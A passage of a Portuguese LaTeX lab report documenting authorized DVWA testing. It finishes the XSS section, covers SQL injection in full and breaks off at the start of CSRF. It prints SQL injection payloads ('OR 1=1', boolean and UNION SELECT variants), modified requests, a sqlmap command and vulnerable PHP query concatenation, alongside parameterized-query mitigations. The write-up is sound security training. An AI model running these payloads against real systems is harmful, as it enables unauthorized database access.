+
+\subsubsection{Causa Técnica}
+
+A causa fundamental observada no cenário vulnerável é a utilização de entrada
+controlada pelo usuário sem tratamento apropriado antes de sua inclusão no
+documento HTML.
+
+Entre as medidas relevantes para prevenção encontram-se:
+
+\begin{itemize}
+    \item utilização de \textit{output encoding} contextual;
+    \item validação adequada das entradas;
+    \item sanitização quando conteúdo HTML precisa ser aceito;
+    \item utilização de frameworks que realizem escaping automaticamente;
+    \item evitar a inserção de dados não confiáveis em contextos executáveis;
+    \item implementação de Content Security Policy como mecanismo adicional de
+    mitigação.
+\end{itemize}
+
+A codificação de saída deve considerar o contexto no qual o dado será utilizado,
+pois HTML, atributos, URLs e JavaScript possuem requisitos distintos de tratamento.
+
+\subsubsection{Classificação do Achado}
+
+A correlação final pode ser resumida conforme a
+Tabela~\ref{tab:owasp-xss}.
+
+\begin{table}[H]
+\centering
+\caption{Correlação da vulnerabilidade XSS com OWASP Top 10}
+\label{tab:owasp-xss}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Característica} & \textbf{Classificação} \\ \hline
+
+Vulnerabilidade &
+Cross-Site Scripting (XSS) \\ \hline
+
+Variantes testadas &
+Reflected XSS e Stored XSS \\ \hline
+
+OWASP Top 10 &
+A03:2021 -- Injection \\ \hline
+
+Componente afetado &
+Processamento e apresentação de entradas controladas pelo usuário \\ \hline
+
+Interpretador final &
+Navegador / mecanismo JavaScript \\ \hline
+
+Causa principal &
+Ausência de tratamento contextual adequado da saída \\ \hline
+
+Aplicação &
+Damn Vulnerable Web Application (DVWA) \\ \hline
+
+Ambiente &
+Laboratório controlado e autorizado \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% flag_atividade2.txt
+% ============================================================
+
+\subsection{\texttt{flag\_atividade2.txt}}
+
+Após a identificação dos campos vulneráveis, execução dos testes de XSS refletido
+e armazenado, documentação das evidências e correlação com o OWASP Top 10,
+foi registrada a flag correspondente à segunda atividade.
+
+\begin{center}
+\fbox{
+    \parbox{0.85\textwidth}{
+        \centering
+        \texttt{Vulnerabilidade XSS identificada e documentada}
+    }
+}
+\end{center}
+
+
+% ============================================================
+% Síntese
+% ============================================================
+
+\subsection{Síntese dos Resultados da Atividade 2}
+
+Os testes realizados demonstraram os mecanismos fundamentais envolvidos em
+vulnerabilidades de Cross-Site Scripting.
+
+No primeiro cenário, correspondente ao \textbf{XSS refletido}, observou-se que
+uma entrada fornecida pelo usuário pode retornar diretamente no documento HTML.
+Quando não existe tratamento adequado, o navegador pode interpretar essa entrada
+como código JavaScript.
+
+No segundo cenário, correspondente ao \textbf{XSS armazenado}, observou-se uma
+condição potencialmente mais abrangente, pois o conteúdo fornecido pelo atacante
+pode permanecer armazenado pela aplicação e ser posteriormente apresentado a
+outros usuários.
+
+Os resultados podem ser sintetizados conforme a
+Tabela~\ref{tab:sintese-xss}.
+
+\begin{table}[H]
+\centering
+\caption{Síntese dos testes de Cross-Site Scripting}
+\label{tab:sintese-xss}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Etapa} & \textbf{Resultado} \\ \hline
+
+Identificação de entradas &
+Foram analisados os parâmetros \texttt{name}, \texttt{txtName} e
+\texttt{mtxMessage}. \\ \hline
+
+XSS Refletido &
+Foi documentado o envio de um payload JavaScript pelo parâmetro
+\texttt{name} e seu processamento no contexto da página. \\ \hline
+
+XSS Armazenado &
+Foi documentado o envio de conteúdo JavaScript para uma funcionalidade
+persistente da aplicação. \\ \hline
+
+Evidência principal &
+Execução de JavaScript controlado pelo usuário no contexto da aplicação.
+\\ \hline
+
+Persistência &
+Presente no cenário de Stored XSS e ausente no cenário de Reflected XSS.
+\\ \hline
+
+OWASP Top 10 &
+A03:2021 -- Injection. \\ \hline
+
+Ambiente &
+DVWA executado em laboratório controlado e autorizado. \\ \hline
+
+\end{tabular}
+\end{table}
+
+A atividade demonstrou ainda que a simples identificação de caracteres especiais
+em um parâmetro não é suficiente para confirmar uma vulnerabilidade XSS. A
+confirmação ocorre quando se verifica que uma entrada controlada pelo usuário
+alcança um contexto no qual é interpretada como conteúdo ativo pelo navegador.
+
+Dessa forma, a análise conjunta da \textbf{requisição HTTP}, da
+\textbf{resposta HTTP}, do \textbf{contexto de inserção}, da
+\textbf{execução do payload} e, quando aplicável, de sua
+\textbf{persistência} fornece evidências técnicas mais consistentes para
+documentar a vulnerabilidade.
+
+Por fim, os resultados foram correlacionados à categoria
+\textbf{A03:2021 -- Injection} do OWASP Top 10, demonstrando a relação entre a
+ausência de tratamento adequado de dados não confiáveis e a possibilidade de
+execução de conteúdo controlado por um atacante no navegador.
+
+
+% ============================================================
+% ATIVIDADE 3 — SQL INJECTION
+% ============================================================
+
+\section{SQL Injection}
+
+\subsection{Contextualização da Atividade}
+
+Nesta atividade foi realizada uma avaliação de vulnerabilidades de
+\textbf{SQL Injection} utilizando como aplicação-alvo o
+\textbf{Damn Vulnerable Web Application (DVWA)}, executado exclusivamente em
+ambiente controlado e autorizado para testes de segurança.
+
+O objetivo da atividade consistiu em identificar parâmetros de entrada potencialmente
+suscetíveis à injeção de comandos SQL, validar manualmente o comportamento por meio
+do \textbf{Burp Suite Repeater} e, posteriormente, confirmar o achado com uma
+ferramenta automatizada.
+
+A metodologia utilizada foi composta pelas seguintes etapas:
+
+\begin{enumerate}
+    \item identificação dos parâmetros de entrada utilizados pelo módulo vulnerável;
+    \item captura da requisição HTTP correspondente;
+    \item envio da requisição para o Burp Suite Repeater;
+    \item modificação manual do parâmetro analisado;
+    \item comparação entre respostas legítimas e respostas modificadas;
+    \item confirmação automatizada da vulnerabilidade;
+    \item correlação do achado com o OWASP Top 10 -- 2021;
+    \item documentação das evidências produzidas.
+\end{enumerate}
+
+A atividade foi executada exclusivamente contra o DVWA, aplicação desenvolvida
+especificamente para treinamento e demonstração de vulnerabilidades.
+
+
+% ============================================================
+% parametros_sqli.txt
+% ============================================================
+
+\subsection{\texttt{parametros\_sqli.txt}}
+
+A primeira etapa consistiu na identificação dos parâmetros utilizados pelo módulo
+\textbf{SQL Injection} do DVWA.
+
+No cenário básico do laboratório, o módulo apresenta um campo destinado à consulta
+de usuários a partir de um identificador numérico.
+
+O principal parâmetro analisado foi:
+
+\begin{verbatim}
+id
+\end{verbatim}
+
+Além dele, a requisição pode conter um parâmetro associado ao envio do formulário,
+como:
+
+\begin{verbatim}
+Submit
+\end{verbatim}
+
+A estrutura típica de uma requisição legítima pode ser representada da seguinte
+maneira:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+A análise demonstrou que o parâmetro \texttt{id} é utilizado pela aplicação como
+entrada para construção de uma consulta ao banco de dados.
+
+Os parâmetros analisados são apresentados na
+Tabela~\ref{tab:parametros-sqli}.
+
+\begin{table}[H]
+\centering
+\caption{Parâmetros analisados no módulo SQL Injection}
+\label{tab:parametros-sqli}
+\begin{tabular}{|p{3cm}|p{3cm}|p{7cm}|}
+\hline
+\textbf{Parâmetro} &
+\textbf{Origem} &
+\textbf{Função observada} \\ \hline
+
+\texttt{id} &
+Campo de entrada &
+Identifica o registro solicitado à aplicação e é utilizado na consulta ao banco
+de dados. \\ \hline
+
+\texttt{Submit} &
+Formulário &
+Indica o envio da consulta realizada pelo usuário. \\ \hline
+
+\end{tabular}
+\end{table}
+
+O parâmetro \texttt{id} foi selecionado como principal alvo dos testes por controlar
+diretamente o valor utilizado durante a consulta.
+
+Uma entrada normal produz comportamento semelhante ao seguinte:
+
+\begin{verbatim}
+id=1
+\end{verbatim}
+
+Enquanto uma entrada contendo caracteres especiais pode alterar a estrutura lógica
+da consulta caso a aplicação não utilize validação adequada ou consultas
+parametrizadas.
+
+
+% ============================================================
+% sqli_manual.txt
+% ============================================================
+
+\subsection{\texttt{sqli\_manual.txt}}
+
+\subsubsection{Captura e Envio ao Burp Suite Repeater}
+
+A requisição correspondente ao módulo SQL Injection foi inicialmente capturada
+utilizando o proxy do \textbf{Burp Suite}.
+
+Após a interceptação, a requisição foi encaminhada para o módulo
+\textbf{Repeater}, permitindo que o parâmetro fosse modificado manualmente e que
+as respostas fossem comparadas de maneira controlada.
+
+Uma requisição legítima de referência foi representada da seguinte maneira:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+A resposta esperada para um identificador válido apresenta os dados associados ao
+registro correspondente.
+
+De forma simplificada:
+
+\begin{verbatim}
+ID: 1
+First name: admin
+Surname: admin
+\end{verbatim}
+
+
+% ------------------------------------------------------------
+% TESTE 1
+% ------------------------------------------------------------
+
+\subsubsection{Teste Manual com Modificação da Condição Lógica}
+
+Para verificar se a entrada fornecida pelo usuário era concatenada diretamente à
+consulta SQL, foi utilizado um payload simples destinado a alterar a lógica da
+expressão.
+
+O payload utilizado foi:
+
+\begin{verbatim}
+1' OR '1'='1' #
+\end{verbatim}
+
+A requisição modificada pode ser representada por:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/sqli/?id=1'%20OR%20'1'%3D'1'%20%23
+&Submit=Submit HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+\end{verbatim}
+
+Quando decodificado, o parâmetro apresenta:
+
+\begin{verbatim}
+id=1' OR '1'='1' #
+\end{verbatim}
+
+A lógica utilizada no payload introduz uma condição sempre verdadeira:
+
+\begin{verbatim}
+'1'='1'
+\end{verbatim}
+
+Caso o valor seja concatenado diretamente à consulta, uma instrução originalmente
+semelhante a:
+
+\begin{verbatim}
+SELECT first_name, last_name
+FROM users
+WHERE user_id = '$id';
+\end{verbatim}
+
+pode assumir uma estrutura lógica equivalente a:
+
+\begin{verbatim}
+SELECT first_name, last_name
+FROM users
+WHERE user_id = '1' OR '1'='1' #';
+\end{verbatim}
+
+O caractere:
+
+\begin{verbatim}
+#
+\end{verbatim}
+
+atua, em determinados bancos de dados compatíveis, como marcador de comentário,
+fazendo com que o restante da instrução seja desconsiderado.
+
+Como a expressão:
+
+\begin{verbatim}
+'1'='1'
+\end{verbatim}
+
+é sempre verdadeira, a condição pode deixar de restringir o resultado a um único
+registro.
+
+
+% ------------------------------------------------------------
+% RESPOSTA
+% ------------------------------------------------------------
+
+\subsubsection{Resposta da Aplicação}
+
+Em um cenário vulnerável do DVWA, a resposta pode apresentar múltiplos registros,
+indicando que a lógica da consulta foi alterada.
+
+Uma resposta resumida pode apresentar estrutura semelhante a:
+
+\begin{verbatim}
+ID: 1' OR '1'='1' #
+
+First name: admin
+Surname: admin
+
+First name: Gordon
+Surname: Brown
+
+First name: Hack
+Surname: Me
+
+First name: Pablo
+Surname: Picasso
+
+First name: Bob
+Surname: Smith
+\end{verbatim}
+
+A diferença entre a consulta legítima e a consulta modificada constitui uma
+evidência importante da vulnerabilidade.
+
+A comparação pode ser representada conforme a
+Tabela~\ref{tab:comparacao-sqli}.
+
+\begin{table}[H]
+\centering
+\caption{Comparação entre requisição legítima e requisição modificada}
+\label{tab:comparacao-sqli}
+\begin{tabular}{|p{3cm}|p{4.5cm}|p{5.5cm}|}
+\hline
+
+\textbf{Teste} &
+\textbf{Entrada} &
+\textbf{Comportamento} \\ \hline
+
+Legítimo &
+\texttt{id=1} &
+Retorno correspondente ao identificador solicitado. \\ \hline
+
+Modificado &
+\texttt{1' OR '1'='1' \#} &
+Possibilidade de retorno de múltiplos registros devido à alteração da condição
+SQL. \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ------------------------------------------------------------
+% TESTE COM ASPAS
+% ------------------------------------------------------------
+
+\subsubsection{Teste Complementar com Caractere de Aspas}
+
+Como etapa complementar, um teste inicial pode ser realizado utilizando apenas o
+caractere:
+
+\begin{verbatim}
+'
+\end{verbatim}
+
+A requisição correspondente apresenta:
+
+\begin{verbatim}
+GET /dvwa/vulnerabilities/sqli/?id='&Submit=Submit HTTP/1.1
+Host: [ENDERECO_DVWA]
+Cookie: PHPSESSID=[SESSAO]; security=low
+Connection: close
+\end{verbatim}
+
+Caso a aplicação exponha um erro do banco de dados, uma resposta semelhante pode
+ser observada:
+
+\begin{verbatim}
+You have an error in your SQL syntax;
+check the manual that corresponds to your MySQL server version
+for the right syntax to use
+\end{verbatim}
+
+Esse comportamento indica que o valor fornecido interferiu diretamente na sintaxe
+da consulta.
+
+Entretanto, a presença de uma mensagem de erro isolada não deve ser considerada
+prova suficiente de exploração. O resultado deve ser correlacionado com outros
+testes, como a alteração controlada da condição lógica.
+
+
+% ------------------------------------------------------------
+% EVIDÊNCIA
+% ------------------------------------------------------------
+
+\subsubsection{Evidência da Vulnerabilidade}
+
+A confirmação manual foi baseada na seguinte sequência de observações:
+
+\begin{enumerate}
+    \item o parâmetro \texttt{id} foi identificado como entrada controlável;
+    \item uma requisição legítima foi utilizada como referência;
+    \item o parâmetro foi modificado no Burp Suite Repeater;
+    \item caracteres SQL alteraram o comportamento da aplicação;
+    \item uma condição lógica verdadeira modificou o conjunto de resultados;
+    \item a resposta apresentou comportamento incompatível com uma consulta
+    restrita a um único identificador.
+\end{enumerate}
+
+O fluxo do teste pode ser representado como:
+
+\begin{center}
+\textbf{Entrada do usuário}
+$\longrightarrow$
+\textbf{Parâmetro \texttt{id}}
+$\longrightarrow$
+\textbf{Consulta SQL}
+$\longrightarrow$
+\textbf{Banco de Dados}
+$\longrightarrow$
+\textbf{Resposta alterada}
+\end{center}
+
+O resultado é consistente com uma vulnerabilidade de
+\textbf{SQL Injection} causada pela inclusão inadequada de entrada controlada pelo
+usuário na consulta executada pelo servidor.
+
+
+% ============================================================
+% sqli_automatizado.txt
+% ============================================================
+
+\subsection{\texttt{sqli\_automatizado.txt}}
+
+\subsubsection{Confirmação Automatizada}
+
+Após a validação manual, a vulnerabilidade foi submetida a uma segunda análise por
+meio de ferramenta automatizada.
+
+Como exemplo de confirmação em ambiente autorizado, foi considerado o
+\textbf{sqlmap}, ferramenta destinada à identificação e validação de vulnerabilidades
+de SQL Injection.
+
+A URL vulnerável analisada possui estrutura semelhante a:
+
+\begin{verbatim}
+http://[ENDERECO_DVWA]/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit
+\end{verbatim}
+
+Como o DVWA exige autenticação, a sessão deve ser mantida durante o teste.
+
+Um exemplo de execução em laboratório é:
+
+\begin{verbatim}
+sqlmap -u "http://[ENDERECO_DVWA]/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" \
+--cookie="PHPSESSID=[SESSAO]; security=low" \
+-p id
+\end{verbatim}
+
+O parâmetro:
+
+\begin{verbatim}
+-p id
+\end{verbatim}
+
+instrui a ferramenta a concentrar os testes especificamente no parâmetro
+\texttt{id}.
+
+Os componentes principais do comando são apresentados na
+Tabela~\ref{tab:sqlmap-parametros}.
+
+\begin{table}[H]
+\centering
+\caption{Parâmetros utilizados na validação automatizada}
+\label{tab:sqlmap-parametros}
+\begin{tabular}{|p{3.5cm}|p{9cm}|}
+\hline
+
+\textbf{Parâmetro} & \textbf{Função} \\ \hline
+
+\texttt{-u} &
+Define a URL que será analisada. \\ \hline
+
+\texttt{--cookie} &
+Mantém a sessão autenticada do DVWA durante a avaliação. \\ \hline
+
+\texttt{-p id} &
+Seleciona explicitamente o parâmetro \texttt{id} para os testes. \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ------------------------------------------------------------
+% SAÍDA VERBOSE SQLMAP
+% ------------------------------------------------------------
+
+\subsubsection{Interpretação da Saída Automatizada}
+
+Durante uma confirmação positiva, a ferramenta pode indicar resultados semelhantes
+ao seguinte formato:
+
+\begin{verbatim}
+[INFO] testing connection to the target URL
+[INFO] checking if the target is protected by some kind of WAF/IPS
+[INFO] testing if GET parameter 'id' is dynamic
+[INFO] GET parameter 'id' appears to be dynamic
+[INFO] heuristic (basic) test shows that GET parameter 'id'
+       might be injectable
+
+[INFO] testing for SQL injection on GET parameter 'id'
+[INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+
+[INFO] GET parameter 'id' appears to be
+       'AND boolean-based blind - WHERE or HAVING clause' injectable
+
+[INFO] testing 'MySQL >= 5.0 error-based'
+[INFO] testing 'MySQL UNION query'
+
+GET parameter 'id' is vulnerable.
+\end{verbatim}
+
+A saída verbose demonstra as diferentes etapas realizadas automaticamente pela
+ferramenta.
+
+Primeiramente, o sqlmap verifica se o parâmetro é dinâmico, isto é, se diferentes
+valores produzem respostas diferentes.
+
+Em seguida, são executados testes destinados a identificar diferentes técnicas de
+injeção.
+
+Dependendo da aplicação e do banco de dados utilizado, uma saída pode apresentar
+informações adicionais semelhantes a:
+
+\begin{verbatim}
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+
+    Type: error-based
+    Title: MySQL >= 5.0 AND error-based
+
+    Type: UNION query
+    Title: Generic UNION query
+
+back-end DBMS: MySQL
+\end{verbatim}
+
+Esses resultados indicam que a ferramenta conseguiu produzir comportamentos
+compatíveis com técnicas de SQL Injection no parâmetro analisado.
+
+
+% ------------------------------------------------------------
+% BOOLEAN BASED
+% ------------------------------------------------------------
+
+\subsubsection{Boolean-Based SQL Injection}
+
+Uma das técnicas que pode ser identificada automaticamente é a
+\textit{Boolean-Based SQL Injection}.
+
+Nesse método, duas condições distintas são comparadas.
+
+Uma condição verdadeira poderia ser representada por:
+
+\begin{verbatim}
+1' AND '1'='1' #
+\end{verbatim}
+
+Enquanto uma condição falsa seria:
+
+\begin{verbatim}
+1' AND '1'='2' #
+\end{verbatim}
+
+Se as respostas produzidas forem significativamente diferentes, a ferramenta pode
+inferir que o valor fornecido está sendo interpretado como parte da lógica SQL.
+
+
+% ------------------------------------------------------------
+% UNION
+% ------------------------------------------------------------
+
+\subsubsection{UNION-Based SQL Injection}
+
+Outra técnica que pode ser identificada em uma aplicação vulnerável consiste no
+uso do operador:
+
+\begin{verbatim}
+UNION SELECT
+\end{verbatim}
+
+Esse operador permite combinar o resultado de duas consultas compatíveis.
+
+No contexto do laboratório, um teste conceitual pode assumir formato semelhante a:
+
+\begin{verbatim}
+1' UNION SELECT NULL,NULL #
+\end{verbatim}
+
+O objetivo inicial é avaliar a compatibilidade entre o número de colunas esperado
+pela consulta original e a expressão adicionada.
+
+A eventual confirmação desse comportamento demonstra que um atacante poderia
+influenciar a estrutura da consulta além de simplesmente modificar uma condição
+booleana.
+
+
+% ------------------------------------------------------------
+% CORRELAÇÃO MANUAL/AUTOMATIZADO
+% ------------------------------------------------------------
+
+\subsubsection{Correlação entre Teste Manual e Automatizado}
+
+Os resultados obtidos pelos dois métodos devem ser analisados em conjunto.
+
+\begin{table}[H]
+\centering
+\caption{Correlação entre validação manual e automatizada}
+\begin{tabular}{|p{4cm}|p{4.5cm}|p{4.5cm}|}
+\hline
+
+\textbf{Característica} &
+\textbf{Burp Suite Repeater} &
+\textbf{sqlmap} \\ \hline
+
+Controle da requisição &
+Manual &
+Automatizado \\ \hline
+
+Parâmetro analisado &
+\texttt{id} &
+\texttt{id} \\ \hline
+
+Validação &
+Comparação direta das respostas &
+Comparação automatizada de múltiplos testes \\ \hline
+
+Principal vantagem &
+Permite compreender o comportamento da aplicação &
+Permite testar múltiplas técnicas de maneira sistemática \\ \hline
+
+Resultado &
+Alteração do comportamento da consulta &
+Identificação automatizada do parâmetro como potencialmente injetável \\ \hline
+
+\end{tabular}
+\end{table}
+
+A confirmação automatizada não substitui a análise manual. A combinação de ambos os
+métodos produz uma evidência mais robusta, pois o teste manual demonstra o
+comportamento da aplicação enquanto o scanner automatizado reproduz e amplia os
+testes de maneira sistemática.
+
+
+% ============================================================
+% owasp_sqli.txt
+% ============================================================
+
+\subsection{\texttt{owasp\_sqli.txt}}
+
+\subsubsection{Correlação com OWASP Top 10 -- 2021}
+
+A vulnerabilidade identificada foi correlacionada com a categoria:
+
+\begin{center}
+\fbox{
+    \parbox{0.80\textwidth}{
+        \centering
+        \textbf{A03:2021 -- Injection}
+    }
+}
+\end{center}
+
+A categoria \textbf{Injection} do OWASP Top 10 -- 2021 inclui vulnerabilidades nas
+quais dados fornecidos por usuários são enviados a um interpretador sem validação,
+normalização ou parametrização adequada.
+
+No caso analisado, o interpretador corresponde ao sistema gerenciador de banco de
+dados.
+
+O fluxo vulnerável pode ser representado por:
+
+\begin{center}
+\textbf{Entrada não confiável}
+$\longrightarrow$
+\textbf{Concatenação inadequada}
+$\longrightarrow$
+\textbf{Consulta SQL}
+$\longrightarrow$
+\textbf{Banco de Dados}
+$\longrightarrow$
+\textbf{Execução não prevista}
+\end{center}
+
+Uma implementação vulnerável poderia apresentar uma construção semelhante a:
+
+\begin{verbatim}
+$query = "SELECT first_name, last_name
+          FROM users
+          WHERE user_id = '$id'";
+\end{verbatim}
+
+Nesse cenário, o valor de:
+
+\begin{verbatim}
+$id
+\end{verbatim}
+
+é incorporado diretamente à instrução SQL.
+
+Caso o usuário forneça:
+
+\begin{verbatim}
+1' OR '1'='1' #
+\end{verbatim}
+
+a semântica da consulta pode ser modificada.
+
+Essa situação caracteriza uma falha de separação entre:
+
+\begin{itemize}
+    \item \textbf{dados fornecidos pelo usuário}; e
+    \item \textbf{comandos interpretados pelo banco de dados}.
+\end{itemize}
+
+
+% ------------------------------------------------------------
+% IMPACTO
+% ------------------------------------------------------------
+
+\subsubsection{Impactos Potenciais}
+
+Uma vulnerabilidade de SQL Injection pode apresentar impacto elevado, dependendo
+dos privilégios concedidos à conta utilizada pela aplicação no banco de dados.
+
+Entre os possíveis impactos encontram-se:
+
+\begin{itemize}
+    \item acesso não autorizado a registros;
+    \item bypass de mecanismos de autenticação;
+    \item leitura de informações sensíveis;
+    \item alteração ou exclusão de registros;
+    \item manipulação da lógica de consultas;
+    \item identificação da estrutura do banco de dados;
+    \item comprometimento da confidencialidade e integridade das informações.
+\end{itemize}
+
+Em cenários de produção, o impacto final depende diretamente do banco utilizado,
+das permissões da conta da aplicação e dos controles adicionais existentes.
+
+
+% ------------------------------------------------------------
+% MITIGAÇÃO
+% ------------------------------------------------------------
+
+\subsubsection{Recomendações de Correção}
+
+A principal medida para prevenção de SQL Injection consiste na utilização de
+\textbf{consultas parametrizadas} ou \textbf{prepared statements}.
+
+Em vez de construir uma consulta por concatenação:
+
+\begin{verbatim}
+$sql = "SELECT * FROM users WHERE user_id = '" . $id . "'";
+\end{verbatim}
+
+deve-se utilizar uma abordagem em que a estrutura SQL e os valores sejam tratados
+separadamente.
+
+Conceitualmente:
+
+\begin{verbatim}
+SELECT *
+FROM users
+WHERE user_id = ?
+\end{verbatim}
+
+O valor fornecido pelo usuário é então associado ao parâmetro utilizando os
+mecanismos disponibilizados pelo driver do banco de dados.
+
+Além disso, recomenda-se:
+
+\begin{itemize}
+    \item validar os tipos de dados esperados;
+    \item utilizar consultas parametrizadas;
+    \item aplicar o princípio do menor privilégio à conta do banco de dados;
+    \item evitar exposição de mensagens detalhadas de erro;
+    \item realizar validação no servidor;
+    \item registrar e monitorar comportamentos anômalos;
+    \item manter bibliotecas e sistemas de gerenciamento de banco atualizados.
+\end{itemize}
+
+
+% ------------------------------------------------------------
+% TABELA OWASP
+% ------------------------------------------------------------
+
+\subsubsection{Classificação Final}
+
+\begin{table}[H]
+\centering
+\caption{Correlação da vulnerabilidade SQL Injection com OWASP Top 10}
+\label{tab:owasp-sqli}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Característica} & \textbf{Classificação} \\ \hline
+
+Vulnerabilidade &
+SQL Injection \\ \hline
+
+Parâmetro analisado &
+\texttt{id} \\ \hline
+
+Método de validação manual &
+Burp Suite Repeater \\ \hline
+
+Método de confirmação &
+sqlmap em ambiente autorizado \\ \hline
+
+OWASP Top 10 &
+A03:2021 -- Injection \\ \hline
+
+Interpretador afetado &
+Sistema gerenciador de banco de dados \\ \hline
+
+Causa principal &
+Inclusão inadequada de entrada não confiável em instruções SQL \\ \hline
+
+Aplicação &
+Damn Vulnerable Web Application (DVWA) \\ \hline
+
+Ambiente &
+Laboratório controlado e autorizado \\ \hline
+
+\end{tabular}
+\end{table}
+
+
+% ============================================================
+% flag_atividade3.txt
+% ============================================================
+
+\subsection{\texttt{flag\_atividade3.txt}}
+
+Após a identificação do parâmetro vulnerável, execução do teste manual,
+confirmação automatizada e correlação com o OWASP Top 10, foi registrada a flag
+exigida para a terceira atividade.
+
+\begin{center}
+\fbox{
+    \parbox{0.88\textwidth}{
+        \centering
+        \texttt{Vulnerabilidade SQL Injection identificada e documentada}
+    }
+}
+\end{center}
+
+
+% ============================================================
+% Síntese da atividade
+% ============================================================
+
+\subsection{Síntese dos Resultados da Atividade 3}
+
+A atividade permitiu demonstrar de forma prática o funcionamento de uma
+vulnerabilidade de SQL Injection e a importância de combinar testes manuais e
+automatizados.
+
+O parâmetro \texttt{id} foi identificado como entrada relevante no módulo de
+SQL Injection do DVWA. Inicialmente, uma requisição legítima foi utilizada como
+linha de base para comparação.
+
+Posteriormente, o Burp Suite Repeater foi utilizado para modificar o valor do
+parâmetro e observar diretamente o comportamento da aplicação.
+
+A inserção de uma condição SQL controlada permitiu demonstrar que a entrada do
+usuário poderia influenciar a lógica da consulta executada no servidor.
+
+A etapa automatizada complementou a análise manual ao utilizar testes sistemáticos
+contra o mesmo parâmetro.
+
+Os resultados podem ser sintetizados conforme a
+Tabela~\ref{tab:sintese-sqli}.
+
+\begin{table}[H]
+\centering
+\caption{Síntese dos resultados de SQL Injection}
+\label{tab:sintese-sqli}
+\begin{tabular}{|p{4cm}|p{9cm}|}
+\hline
+
+\textbf{Etapa} & \textbf{Resultado} \\ \hline
+
+Identificação de parâmetros &
+O parâmetro \texttt{id} foi identificado como entrada utilizada pela consulta.
+\\ \hline
+
+Teste manual &
+A requisição foi modificada utilizando o Burp Suite Repeater. \\ \hline
+
+Payload de validação &
+\texttt{1' OR '1'='1' \#} \\ \hline
+
+Evidência &
+Alteração do conjunto de resultados retornado pela aplicação. \\ \hline
+
+Teste automatizado &
+Utilização do sqlmap contra o parâmetro \texttt{id} em ambiente autorizado. \\ \hline
+
+Correlação &
+O comportamento manual e automatizado apresentou evidências compatíveis com
+SQL Injection. \\ \hline
+
+OWASP Top 10 &
+A03:2021 -- Injection. \\ \hline
+
+Aplicação &
+Damn Vulnerable Web Application (DVWA). \\ \hline
+
+\end{tabular}
+\end{table}
+
+A análise também demonstrou que ferramentas automatizadas não devem ser utilizadas
+isoladamente como única evidência de uma vulnerabilidade. O Burp Suite Repeater
+possibilitou compreender de maneira detalhada a relação entre a entrada enviada,
+a consulta executada e a resposta recebida, enquanto o sqlmap permitiu realizar
+uma confirmação complementar e sistemática.
+
+Concluiu-se que a vulnerabilidade ocorre pela ausência de separação adequada entre
+dados e comandos SQL. Como principal medida de mitigação, destaca-se o uso de
+\textbf{consultas parametrizadas}, associado à validação de entrada e à aplicação
+do princípio do menor privilégio no banco de dados.
+
+Dessa forma, a atividade demonstrou tanto o processo de identificação e confirmação
+de SQL Injection quanto a interpretação técnica necessária para relacionar o
+achado à categoria \textbf{A03:2021 -- Injection} do OWASP Top 10.
+
+
+
+% ============================================================
+% ATIVIDADE 4 — CROSS-SITE REQUEST FORGERY (CSRF)
+% ============================================================
+
+\section{Cross-Site Request Forgery (CSRF)}
+
+\subsection{Contextualização da Atividade}
+
+Nesta atividade foi realizada uma avaliação de vulnerabilidades de
+\textbf{Cross-Site Request Forgery (CSRF)} utilizando como aplicação-alvo o
+\textbf{Damn Vulnerable Web Application (DVWA)}, executado exclusivamente em
+ambiente controlado e autorizado para testes de segurança.
+
+O objetivo consistiu em identificar funcionalidades autenticadas capazes de
+produzir alterações relevantes na aplicação, analisar a existência de mecanismos
+de proteção contra CSRF, executar uma requisição forjada e correlacionar os
+resultados com os alertas produzidos pelo OWASP ZAP.
+
+O fluxo geral analisado pode ser representado da seguinte maneira:
+
+\begin{center}
+\textbf{Usuário autenticado}
+$\longrightarrow$
+\textbf{Sessão válida}
+$\longrightarrow$
+\textbf{Requisição sensível}
+$\longrightarrow$
+\textbf{Servidor}
+$\longrightarrow$
+\textbf{Alteração de estado}
+\end{center}
+
+O risco de CSRF ocorre quando uma aplicação aceita uma requisição sensível baseada
+apenas na sessão autenticada do usuário, sem validar adequadamente se a solicitação
+foi originada de uma interface legítima da própria aplicação.
+
+A metodologia adotada foi dividida nas seguintes etapas:
+
+\begin{enumerate}
+    \item identificação de funcionalidades autenticadas capazes de alterar estado;
+    \item captura da requisição legítima;
+    \item análise da presença de token CSRF;
+    \item avaliação de mecanismos alternativos de proteção;
+    \item construção de uma requisição forjada;
+    \item execução controlada do teste;
+    \item validação dos resultados utilizando OWASP ZAP;
+    \item correlação do achado com o OWASP Top 10 -- 2021.
+\end{enumerate}
+
+
+% ============================================================
+% funcionalidades_csrf.txt
+% ============================================================
+
+\subsection{\texttt{funcionalidades\_csrf.txt}}
+
+A primeira etapa consistiu na identificação de funcionalidades que executassem
+ações sensíveis dentro de uma sessão autenticada.
+
+No módulo \textbf{CSRF} do DVWA, foi identificada a funcionalidade destinada à
+\textbf{alteração da senha do usuário autenticado}.
+
+A página correspondente pode apresentar estrutura semelhante a:
+
+\begin{verbatim}
+http://[ENDERECO_DVWA]/dvwa/vulnerabilities/csrf/
+\end{verbatim}
+
+A funcionalidade solicita dois valores:
+
+\begin{itemize}
+    \item nova senha;
